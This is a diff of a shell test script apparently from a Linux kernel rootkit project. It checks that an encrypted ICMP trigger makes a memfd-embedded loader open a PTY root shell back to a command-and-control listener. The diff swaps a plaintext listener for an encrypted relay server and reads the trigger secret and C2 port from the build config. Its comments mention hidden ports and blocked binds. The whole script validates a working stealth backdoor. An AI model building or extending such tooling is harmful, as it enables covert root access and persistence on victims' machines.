@@ -59,31 +59,9 @@ fi
 
 # ---- 4. ICMP trigger → PTY root shell ----
 echo "4. ICMP trigger → PTY root shell:"
-if [ -f /tmp/e2e_c2_listener.py ]; then
-    rm -f /tmp/e2e_c2_listener.py
-fi
-cat > /tmp/e2e_c2_listener.py <<'PYEOF'
-import socket, time, sys
-srv = socket.socket()
-srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-srv.bind(("127.0.0.1", 8443))
-srv.listen(1)
-srv.settimeout(20)
-try:
-    c, a = srv.accept()
-    c.settimeout(10)
-    c.sendall(b"id -u\n")
-    time.sleep(2)
-    data = c.recv(4096)
-    if b"\r0" in data or data.strip().endswith(b"0"):
-        print("SHELL_ROOT_OK")
-    else:
-        print("SHELL_FAIL:", repr(data[:100]))
-    c.close()
-except Exception as e:
-    print("SHELL_FAIL:", e)
-srv.close()
-PYEOF
+# The loader speaks the ChaCha20-framed relay, so a plaintext listener would
+# only ever see ciphertext. server/c2_session.py is the matching peer (same
+# code the battery C8 check uses); it is started further below.
 
 # v6: loader is EMBEDDED in the module (memfd exec) — assert NO loader
 # file exists on the rootfs.
@@ -94,35 +72,38 @@ else
 fi
 
 # NOTE: the embedded loader targets the production C2 port from the
-# module build (config.mk C2_PORT). For the local test the listener must
-# bind the SAME port the module was built with. The module blocks new
-# binds on hidden port 443 — so for test builds, use C2_PORT=8443 in
-# config.mk before `make release`, and the listener below uses 8443.
+# module build (config.mk C2_PORT). Use the SAME port here; the module
+# blocks new binds on the hidden port.
 SCRIPT_DIR="$(cd "$(dirname "$0")/.." && pwd)"
+C2SRV="$SCRIPT_DIR/server/c2_session.py"
 
-# Start listener, send ENCRYPTED trigger (scripts/trigger.py), check result
-nohup python3 /tmp/e2e_c2_listener.py > /tmp/e2e_result.txt 2>&1 &
-LPID=$!
-sleep 1
-
-SCRIPT_DIR="$(cd "$(dirname "$0")/.." && pwd)"
-# the secret/seq are per-build in config.mk — feed them to the trigger
+# the secret/seq/port are per-build in config.mk — feed them to the trigger
 if [ -f "$SCRIPT_DIR/config.mk" ]; then
     TRIGGER_SECRET=$(awk '$1=="TRIGGER_SECRET"{print $3}' "$SCRIPT_DIR/config.mk")
     ICMP_MAGIC_SEQ=$(awk '$1=="ICMP_MAGIC_SEQ"{print $3}' "$SCRIPT_DIR/config.mk")
+    C2_PORT=$(awk '$1=="C2_PORT"{print $3}' "$SCRIPT_DIR/config.mk")
 fi
+C2_PORT=${C2_PORT:-8443}
 export TRIGGER_SECRET ICMP_MAGIC_SEQ
-python3 "$SCRIPT_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
 
-sleep 8
-kill $LPID 2>/dev/null
-
-if grep -q "SHELL_ROOT_OK" /tmp/e2e_result.txt; then
-    ok "ICMP → PTY root shell (id -u = 0)"
+if [ ! -f "$C2SRV" ]; then
+    bad "server/c2_session.py missing — cannot speak the encrypted relay"
 else
-    bad "ICMP trigger failed: $(cat /tmp/e2e_result.txt 2>/dev/null | head -1)"
+    nohup python3 -u "$C2SRV" --listen "$C2_PORT" --secret "$TRIGGER_SECRET" \
+        --auto-cmd 'id -u' > /tmp/e2e_result.txt 2>/tmp/e2e_c2.err &
+    LPID=$!
+    sleep 1
+    python3 "$SCRIPT_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+    sleep 30
+    kill $LPID 2>/dev/null
+    if tr -d '\r' < /tmp/e2e_result.txt | grep -qx '0'; then
+        ok "ICMP → PTY root shell (id -u = 0, encrypted relay)"
+    else
+        bad "ICMP trigger failed: $(head -c 200 /tmp/e2e_result.txt 2>/dev/null | tr '\n' ' ')"
+    fi
+    rm -f /tmp/e2e_c2.err
 fi
-rm -f /tmp/e2e_c2_listener.py /tmp/e2e_result.txt
+rm -f /tmp/e2e_result.txt
 
 # ---- 5. No plaintext .ko on disk ----
 echo "5. Plaintext .ko on disk:"
